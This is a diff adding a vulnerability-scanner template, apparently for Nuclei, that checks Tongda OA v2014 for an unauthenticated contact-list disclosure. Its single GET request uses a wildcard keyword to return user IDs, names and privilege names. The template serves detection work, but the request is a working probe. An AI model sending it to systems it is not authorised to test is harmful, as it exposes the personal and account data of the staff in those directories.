@@ -1,0 +1,25 @@
+id: tongda-contact-list-exposure
+info:
+  name: Tongda OA v2014 Get Contactlistt - Sensitive Information Disclosure
+  severity: medium
+  tags:
+  - tongda
+  - oa
+  - exposure
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/mobile/inc/get_contactlist.php?P=1&KWORD=%25&isuser_info=3'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - 'user_uid":'
+    - 'user_name":'
+    - 'priv_name":'
+  - type: status
+    status:
+    - 200
